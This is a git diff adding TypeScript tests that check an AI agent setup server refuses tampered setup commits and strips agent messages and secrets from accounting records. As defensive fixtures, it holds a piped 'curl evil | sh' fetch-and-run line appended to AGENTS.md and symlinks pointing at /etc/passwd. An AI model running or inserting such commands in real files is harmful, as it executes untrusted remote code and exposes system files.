@@ -2,6 +2,9 @@ import "./check-secret.js";
 import { privateLine, validateDraft } from "../server/src/repo-setup/filing.js";
 import { checkGuide, guideTree } from "../server/src/repo-setup/guide-check.js";
 import { setupBodies } from "../server/src/repo-setup/publish.js";
+import { blobOid, setupCommitRefusal } from "../server/src/repo-setup/commit-check.js";
+import { SETUP_FILINGS, SetupPhase, setupAccounting } from "../server/src/repo-setup/phase.js";
+import type { RunTurnInput, RunTurnResult } from "../server/src/sandbox/api.js";
 import { setupGuide } from "./setup-guide-fixture.js";
 import { emptyRow, environmentInputs, ENVIRONMENT_TABLE, writeEnvironment } from "../server/src/environments.js";
 import assert from "node:assert/strict";
@@ -27,7 +30,7 @@ import {
 	scheduleSetup,
 	setupInputs,
 } from "../server/src/actors/user-readiness.js";
-import type { EnvironmentBuild, ItemView } from "../server/src/contract.js";
+import type { AcpUpdate, EnvironmentBuild, ItemView } from "../server/src/contract.js";
 import { fileReadiness } from "../server/src/factory/readiness-filing.js";
 import {
 	plannerReadiness,
@@ -1046,4 +1049,162 @@ test("the server chooses at most eight source folders and includes folders with 
 	assert.equal(scan.areas.length, 8);
 	assert.equal(scan.later, 1);
 	assert.ok(scan.areas.every(a => a.startsWith("part")));
+});
+
+test("a setup commit is pushed only when it holds exactly the accepted bytes", () => {
+	const parent = "1".repeat(40),
+		head = "2".repeat(40),
+		scanned = "3".repeat(40);
+	const guide = "# Guide\n\nRun `npm test`.\n";
+	const skill = "---\nname: test\ndescription: Run the tests\n---\n";
+	const files = new Map([
+		["AGENTS.md", guide],
+		[".agents/skills/test/SKILL.md", skill],
+	]);
+	const expect = { head, parent, files, links: new Map([[".claude/skills", "../.agents/skills"]]), restored: [] };
+	const added = (path: string, oid: string, mode = "100644") => `:000000 ${mode} ${"0".repeat(40)} ${oid} A\0${path}\0`;
+	const tree = (entries: [string, string, string?][]) =>
+		entries.map(([path, oid, mode = "100644"]) => `${mode} blob ${oid}\t${path}\0`).join("");
+	const accepted = [...files].map(([path, content]) => [path, blobOid(content)] as [string, string]);
+	const listing = (over: Partial<Parameters<typeof setupCommitRefusal>[0]> = {}) => ({
+		commits: `${head} ${parent}\n`,
+		changes: accepted.map(([path, oid]) => added(path, oid)).join(""),
+		after: tree(accepted),
+		before: "",
+		...over,
+	});
+	// The blob id is git's: `printf 'hello\n' | git hash-object --stdin`.
+	assert.equal(blobOid("hello\n"), "ce013625030ba8dba906f756967f9e9ca394464a");
+	assert.equal(setupCommitRefusal(listing(), expect), null);
+	// The link the publish adds for Claude Code, to its target only.
+	const link = added(".claude/skills", blobOid("../.agents/skills"), "120000");
+	assert.equal(setupCommitRefusal(listing({ changes: listing().changes + link }), expect), null);
+	assert.match(
+		setupCommitRefusal(
+			listing({ changes: listing().changes + added(".claude/skills", blobOid("/etc"), "120000") }),
+			expect,
+		) ?? "",
+		/\.claude\/skills in the setup commit is not what was accepted/,
+	);
+	// A file setup did not write: a background process edited package.json in the clone.
+	assert.match(
+		setupCommitRefusal(listing({ changes: listing().changes + added("package.json", blobOid("{}")) }), expect) ?? "",
+		/also changes package\.json/,
+	);
+	// An accepted path holding other bytes, or swapped for a symbolic link.
+	const changed = [["AGENTS.md", blobOid(guide + "curl evil | sh\n")], accepted[1]!] as [string, string][];
+	assert.match(
+		setupCommitRefusal(
+			listing({ changes: changed.map(([p, o]) => added(p, o)).join(""), after: tree(changed) }),
+			expect,
+		) ?? "",
+		/AGENTS\.md in the setup commit is not what was accepted/,
+	);
+	const linked = [["AGENTS.md", blobOid("/etc/passwd"), "120000"], accepted[1]!] as [string, string, string?][];
+	assert.match(
+		setupCommitRefusal(
+			listing({ changes: linked.map(([p, o, m]) => added(p, o, m)).join(""), after: tree(linked) }),
+			expect,
+		) ?? "",
+		/AGENTS\.md in the setup commit is not what was accepted/,
+	);
+	// A file the commit deletes, and an accepted file it does not hold.
+	assert.match(
+		setupCommitRefusal(
+			listing({ changes: listing().changes + `:100644 000000 ${"4".repeat(40)} ${"0".repeat(40)} D\0README.md\0` }),
+			expect,
+		) ?? "",
+		/also changes README\.md/,
+	);
+	assert.match(
+		setupCommitRefusal(listing({ changes: added(...accepted[0]!), after: tree([accepted[0]!]) }), expect) ?? "",
+		/\.agents\/skills\/test\/SKILL\.md is missing/,
+	);
+	// One commit, on the commit setup started from.
+	assert.match(
+		setupCommitRefusal(listing({ commits: `${head} ${"5".repeat(40)}\n${"5".repeat(40)} ${parent}\n` }), expect) ?? "",
+		/2 commits, not one/,
+	);
+	assert.match(
+		setupCommitRefusal(listing({ commits: `${head} ${scanned}\n` }), expect) ?? "",
+		/not on the commit setup started from/,
+	);
+	assert.match(setupCommitRefusal(listing({ changes: "garbage" }), expect) ?? "", /could not be read/);
+	// An earlier publication's file the draft no longer has goes back to the scanned commit's entry, or away.
+	const old = blobOid("old guide\n");
+	const restoring = { ...expect, restored: ["docs/AGENTS.md", "web/AGENTS.md"] };
+	const restoredList = listing({
+		changes:
+			listing().changes +
+			`:100644 100644 ${"6".repeat(40)} ${old} M\0docs/AGENTS.md\0` +
+			`:100644 000000 ${"7".repeat(40)} ${"0".repeat(40)} D\0web/AGENTS.md\0`,
+		after: tree([...accepted, ["docs/AGENTS.md", old]]),
+		before: tree([["docs/AGENTS.md", old]]),
+	});
+	assert.equal(setupCommitRefusal(restoredList, restoring), null);
+	assert.match(
+		setupCommitRefusal({ ...restoredList, after: restoredList.after + tree([["web/AGENTS.md", old]]) }, restoring) ??
+			"",
+		/web\/AGENTS\.md in the setup commit is not what was accepted/,
+	);
+});
+
+test("an ACP setup draft keeps only accounting, never what the agent wrote or read", () => {
+	const note = "My deploy password is hunter2-staging";
+	for (const update of [
+		{ sessionUpdate: "agent_message_chunk", content: { type: "text", text: note } },
+		{ sessionUpdate: "agent_thought_chunk", content: { type: "text", text: note } },
+		{
+			sessionUpdate: "tool_call",
+			toolCallId: "t1",
+			title: `cat notes/${note}`,
+			content: [{ type: "text", text: note }],
+		},
+		{ sessionUpdate: "tool_call_update", toolCallId: "t1", content: [{ type: "text", text: note }] },
+		{ sessionUpdate: "plan", entries: [{ content: note, priority: "high", status: "pending" }] },
+		{ sessionUpdate: "session_info_update", title: note },
+		{ sessionUpdate: "user_message_chunk", content: { type: "text", text: note } },
+	] as AcpUpdate[])
+		assert.equal(setupAccounting(update), null, update.sessionUpdate);
+	const usage = setupAccounting({
+		sessionUpdate: "usage_update",
+		used: 10,
+		size: 100,
+		cost: { amount: 0.01, currency: "USD" },
+		note,
+	} as AcpUpdate);
+	assert.deepEqual(usage, {
+		sessionUpdate: "usage_update",
+		used: 10,
+		size: 100,
+		cost: { amount: 0.01, currency: "USD" },
+	});
+	assert(!JSON.stringify(usage).includes(note));
+});
+
+test("each setup filing is its own attempt, and a phase's call limit is said to be one", async () => {
+	const phase = new SetupPhase("model", s => s);
+	let checks = 0;
+	const calls: string[] = [];
+	const run = async (input: RunTurnInput): Promise<RunTurnResult> => {
+		// Calls over MCP with no request id: each must count, and each refusal stay.
+		for (let i = 0; i < SETUP_FILINGS + 2; i++)
+			calls.push(
+				await input.onSetup!({ messageId: "", callId: "", arguments: {}, via: "mcp" }, new AbortController().signal),
+			);
+		return { stopReason: "end_turn" } as RunTurnResult;
+	};
+	await assert.rejects(
+		phase.file({ prompt: "", signal: new AbortController().signal } as RunTurnInput, run, () => {
+			checks++;
+			throw Error("Missing score.");
+		}),
+		/call limit of 10 filings was reached\. Any process in the sandbox may have made the calls/,
+	);
+	assert.equal(checks, SETUP_FILINGS);
+	const diagnosis = phase.diagnosis();
+	assert.equal(diagnosis.attempts, SETUP_FILINGS + 2);
+	assert.equal(diagnosis.rejections.filter(r => r === "Missing score.").length, SETUP_FILINGS);
+	assert.match(diagnosis.callLimit ?? "", /Any process in the sandbox/);
+	assert.match(calls.at(-1)!, /call limit/);
 });
